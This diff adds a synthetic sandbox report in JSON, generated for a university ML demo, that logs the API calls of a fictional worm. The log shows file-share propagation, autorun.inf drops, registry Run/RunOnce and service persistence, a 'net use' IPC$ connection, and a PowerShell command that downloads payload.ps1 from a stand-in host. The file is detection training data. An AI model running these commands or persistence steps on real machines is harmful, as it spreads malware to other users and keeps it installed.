@@ -1,0 +1,1103 @@
+{
+  "info": {
+    "id": 43,
+    "score": 6.99,
+    "malscore": 6.99,
+    "duration": 129,
+    "machine": {
+      "name": "win10-sandbox",
+      "label": "synthetic"
+    }
+  },
+  "target": {
+    "file": {
+      "name": "syn-wor-0077.exe",
+      "sha256": "b9d21a5a127f649000bdabf083728d0a4802c9fc2c0b1a25aebc2eaa32e821b8",
+      "size": 199996
+    }
+  },
+  "behavior": {
+    "processes": [
+      {
+        "process_id": 1043,
+        "process_name": "syn-wor-0077.exe",
+        "first_seen": 0.1,
+        "calls": [
+          {
+            "api": "LoadLibraryExW",
+            "category": "system",
+            "timestamp": 1.493,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 2.849,
+            "arguments": {}
+          },
+          {
+            "api": "GetTickCount",
+            "category": "system",
+            "timestamp": 4.76,
+            "arguments": {}
+          },
+          {
+            "api": "GetProcAddress",
+            "category": "system",
+            "timestamp": 6.433,
+            "arguments": {}
+          },
+          {
+            "api": "GetTickCount",
+            "category": "system",
+            "timestamp": 6.647,
+            "arguments": {}
+          },
+          {
+            "api": "GetProcAddress",
+            "category": "system",
+            "timestamp": 7.222,
+            "arguments": {}
+          },
+          {
+            "api": "GetLastError",
+            "category": "system",
+            "timestamp": 7.964,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 9.304,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 11.063,
+            "arguments": {}
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 11.545,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\beta_10.exe"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 12.739,
+            "arguments": {
+              "FileName": "E:\\autorun_11.inf"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 13.375,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\alpha_12.dll"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 14.248,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\mail_13.exe"
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 15.053,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.12.204",
+              "Port": 445
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 15.744,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "10.0.0.189",
+              "Port": 443
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 15.968,
+            "arguments": {}
+          },
+          {
+            "api": "socket",
+            "category": "network",
+            "timestamp": 16.715,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.14.158",
+              "Port": 443
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 17.312,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "203.0.113.238",
+              "Port": 445
+            }
+          },
+          {
+            "api": "recv",
+            "category": "network",
+            "timestamp": 18.313,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "10.0.11.114",
+              "Port": 443
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 18.718,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\backup_2"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 20.134,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\updateshare"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 20.987,
+            "arguments": {}
+          },
+          {
+            "api": "CreateThread",
+            "category": "system",
+            "timestamp": 22.863,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 23.391,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 23.965,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 24.776,
+            "arguments": {}
+          },
+          {
+            "api": "WinHttpReadData",
+            "category": "network",
+            "timestamp": 25.548,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "203.0.113.238",
+              "Port": 443
+            }
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 25.705,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 26.164,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 27.309,
+            "arguments": {}
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 29.223,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\AppData\\Local\\Temp\\backup_3.tmp"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 30.792,
+            "arguments": {
+              "FileName": "C:\\Users\\bob\\AppData\\Local\\Temp\\alpha_4.tmp"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 31.636,
+            "arguments": {
+              "FileName": "C:\\Users\\dave\\AppData\\Local\\Temp\\mail_5.tmp"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 31.715,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\beta_1.exe"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 33.271,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\auth_2.exe"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 33.585,
+            "arguments": {
+              "FileName": "E:\\autorun_3.inf"
+            }
+          },
+          {
+            "api": "recv",
+            "category": "network",
+            "timestamp": 34.086,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "10.0.11.114",
+              "Port": 443
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 35.976,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.1.90",
+              "Port": 445
+            }
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 36.266,
+            "arguments": {}
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 37.578,
+            "arguments": {
+              "CommandLine": "cmd.exe /c dir \\\\fileserver\\share"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 38.485,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\update_5"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 39.684,
+            "arguments": {
+              "CommandLine": "cmd.exe /c copy alpha.exe \\\\fileserver\\share\\\\"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 40.264,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\cloud_worm"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 41.236,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 41.625,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 43.432,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 43.62,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\sync_14.exe"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 43.817,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 45.334,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 46.457,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 46.872,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 47.665,
+            "arguments": {}
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 48.122,
+            "arguments": {
+              "FileName": "C:\\Users\\hr\\Documents\\backup_2.doc"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 49.565,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_3.txt"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 50.568,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\Documents\\backup_4.doc"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 50.809,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_5.txt"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 52.551,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\Documents\\backup_6.doc"
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 53.616,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "192.0.2.253",
+              "Port": 445
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 55.199,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.12.204",
+              "Port": 443
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 56.977,
+            "arguments": {
+              "CommandLine": "cmd.exe /c dir \\\\fileserver\\share"
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 58.645,
+            "arguments": {
+              "CommandLine": "net.exe use \\\\10.0.168.168\\IPC$"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 60.505,
+            "arguments": {
+              "CommandLine": "cmd.exe /c copy alpha.exe \\\\fileserver\\share\\\\"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 61.488,
+            "arguments": {
+              "FileName": "C:\\Users\\bob\\AppData\\Local\\Temp\\mail_2.tmp"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 62.014,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\AppData\\Local\\Temp\\backup_3.tmp"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 63.881,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 65.833,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 66.976,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 68.613,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 70.408,
+            "arguments": {
+              "FileName": "E:\\autorun_3.inf"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 71.495,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\cloud_4.dll"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 73.227,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\portal_5.exe"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 75.041,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\backup_6.exe"
+            }
+          },
+          {
+            "api": "socket",
+            "category": "network",
+            "timestamp": 76.344,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "10.0.11.114",
+              "Port": 443
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 77.471,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.1.90",
+              "Port": 445
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 77.692,
+            "arguments": {}
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 79.552,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "192.0.2.253",
+              "Port": 445
+            }
+          },
+          {
+            "api": "GetAdaptersInfo",
+            "category": "system",
+            "timestamp": 81.295,
+            "arguments": {}
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 82.021,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "10.0.0.189",
+              "Port": 445
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 83.713,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\cloud_worm"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 85.287,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\backup_2"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 85.973,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\updateshare"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 86.997,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_worm"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 88.729,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\update_5"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 90.212,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\filesshare"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 91.856,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 92.894,
+            "arguments": {
+              "FileName": "C:\\Users\\hr\\Documents\\backup_2.doc"
+            }
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 94.162,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 94.564,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 94.843,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 96.595,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 97.299,
+            "arguments": {}
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 98.201,
+            "arguments": {
+              "FileName": "C:\\Users\\hr\\Documents\\beta_8.doc"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 99.668,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_9.txt"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 100.96,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\Documents\\files_10.doc"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 102.048,
+            "arguments": {
+              "FileName": "C:\\Users\\alice\\AppData\\Local\\Temp\\mail_1.tmp"
+            }
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 102.374,
+            "arguments": {
+              "FileName": "C:\\Users\\bob\\AppData\\Local\\Temp\\mail_2.tmp"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 103.948,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\AppData\\Local\\Temp\\backup_3.tmp"
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 104.774,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.14.158",
+              "Port": 445
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 106.607,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "203.0.113.238",
+              "Port": 443
+            }
+          },
+          {
+            "api": "send",
+            "category": "network",
+            "timestamp": 108.413,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "10.0.11.114",
+              "Port": 445
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 110.194,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.1.90",
+              "Port": 443
+            }
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 110.312,
+            "arguments": {
+              "HostName": "bmdkff3.portal.example",
+              "IpAddress": "10.0.13.14",
+              "Port": 445
+            }
+          },
+          {
+            "api": "NetShareEnum",
+            "category": "network",
+            "timestamp": 111.034,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "192.0.2.253",
+              "Port": 443
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 111.485,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\backup_2"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 111.835,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\updateshare"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 112.435,
+            "arguments": {
+              "CommandLine": "cmd.exe /c copy alpha.exe \\\\fileserver\\share\\\\"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 113.937,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\update_5"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 115.084,
+            "arguments": {
+              "RegKey": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\filesshare"
+            }
+          },
+          {
+            "api": "WinExec",
+            "category": "process",
+            "timestamp": 116.938,
+            "arguments": {
+              "CommandLine": "net.exe use \\\\10.0.168.168\\IPC$"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 117.654,
+            "arguments": {}
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 118.083,
+            "arguments": {
+              "CommandLine": "powershell.exe -c Invoke-WebRequest http://update.backup.example/payload.ps1"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 120.037,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 121.605,
+            "arguments": {}
+          },
+          {
+            "api": "GetSystemInfo",
+            "category": "system",
+            "timestamp": 123.509,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 124.551,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\files_16.dll"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 124.942,
+            "arguments": {
+              "FileName": "C:\\Users\\Public\\backup_17.exe"
+            }
+          },
+          {
+            "api": "CopyFileW",
+            "category": "file",
+            "timestamp": 125.073,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\mail_18.exe"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 126.561,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_1.txt"
+            }
+          },
+          {
+            "api": "SetFileAttributesW",
+            "category": "file",
+            "timestamp": 126.709,
+            "arguments": {
+              "FileName": "C:\\Users\\hr\\Documents\\backup_2.doc"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 126.797,
+            "arguments": {
+              "FileName": "\\\\fileserver\\share\\readme_3.txt"
+            }
+          },
+          {
+            "api": "connect",
+            "category": "network",
+            "timestamp": 128.588,
+            "arguments": {
+              "HostName": "ujslru1.update.example",
+              "IpAddress": "192.0.2.253",
+              "Port": 443
+            }
+          },
+          {
+            "api": "recv",
+            "category": "network",
+            "timestamp": 129.942,
+            "arguments": {
+              "HostName": "scan-2.mail.invalid",
+              "IpAddress": "10.0.12.204",
+              "Port": 445
+            }
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 130.522,
+            "arguments": {}
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 130.837,
+            "arguments": {}
+          }
+        ]
+      }
+    ],
+    "summary": {
+      "files": [
+        "C:\\Users\\Public\\beta_1.exe",
+        "\\\\fileserver\\share\\auth_2.exe",
+        "E:\\autorun_3.inf",
+        "C:\\Windows\\Temp\\cloud_4.dll",
+        "C:\\Users\\Public\\portal_5.exe",
+        "\\\\fileserver\\share\\backup_6.exe",
+        "E:\\autorun_7.inf",
+        "C:\\Windows\\Temp\\sync_8.dll",
+        "C:\\Users\\Public\\update_9.exe",
+        "\\\\fileserver\\share\\beta_10.exe",
+        "E:\\autorun_11.inf",
+        "C:\\Windows\\Temp\\alpha_12.dll",
+        "C:\\Users\\Public\\mail_13.exe",
+        "\\\\fileserver\\share\\sync_14.exe",
+        "E:\\autorun_15.inf",
+        "C:\\Windows\\Temp\\files_16.dll",
+        "C:\\Users\\Public\\backup_17.exe",
+        "\\\\fileserver\\share\\mail_18.exe",
+        "\\\\fileserver\\share\\readme_1.txt",
+        "C:\\Users\\hr\\Documents\\backup_2.doc",
+        "\\\\fileserver\\share\\readme_3.txt",
+        "C:\\Users\\carol\\Documents\\backup_4.doc",
+        "\\\\fileserver\\share\\readme_5.txt",
+        "C:\\Users\\carol\\Documents\\backup_6.doc",
+        "\\\\fileserver\\share\\readme_7.txt",
+        "C:\\Users\\hr\\Documents\\beta_8.doc",
+        "\\\\fileserver\\share\\readme_9.txt",
+        "C:\\Users\\erin\\Documents\\files_10.doc"
+      ],
+      "keys": [
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\cloud_worm",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\backup_2",
+        "HKLM\\SYSTEM\\CurrentControlSet\\Services\\updateshare",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_worm",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\update_5",
+        "HKLM\\SYSTEM\\CurrentControlSet\\Services\\filesshare"
+      ],
+      "mutexes": [
+        "Global\\worm_43"
+      ],
+      "executed_commands": [
+        "net.exe use \\\\10.0.168.168\\IPC$",
+        "cmd.exe /c copy alpha.exe \\\\fileserver\\share\\\\",
+        "powershell.exe -c Invoke-WebRequest http://update.backup.example/payload.ps1",
+        "cmd.exe /c dir \\\\fileserver\\share"
+      ]
+    }
+  },
+  "network": {
+    "dns": [
+      {
+        "request": "ujslru1.update.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "10.0.11.114"
+          },
+          {
+            "data": "10.0.1.90"
+          }
+        ]
+      },
+      {
+        "request": "scan-2.mail.invalid",
+        "type": "A",
+        "answers": [
+          {
+            "data": "10.0.11.114"
+          },
+          {
+            "data": "10.0.1.90"
+          }
+        ]
+      },
+      {
+        "request": "bmdkff3.portal.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "10.0.11.114"
+          },
+          {
+            "data": "10.0.1.90"
+          }
+        ]
+      }
+    ],
+    "http": [
+      {
+        "host": "ujslru1.update.example",
+        "uri": "https://ujslru1.update.example/download",
+        "method": "GET"
+      },
+      {
+        "host": "scan-2.mail.invalid",
+        "uri": "https://scan-2.mail.invalid/update",
+        "method": "GET"
+      }
+    ],
+    "hosts": [
+      "10.0.11.114",
+      "10.0.1.90",
+      "10.0.13.14",
+      "192.0.2.253",
+      "10.0.12.204",
+      "10.0.0.189",
+      "192.0.2.35",
+      "10.0.14.158",
+      "203.0.113.238"
+    ],
+    "tcp": [
+      {
+        "dst": "10.0.11.114:443",
+        "dport": 443
+      },
+      {
+        "dst": "10.0.1.90:445",
+        "dport": 445
+      }
+    ]
+  },
+  "metadata": {
+    "synthetic": true,
+    "family": "worm",
+    "disclaimer": "SYNTHETIC DATA - NOT REAL MALWARE. Generated for a university ML demo. No executable content is produced or executed."
+  }
+}
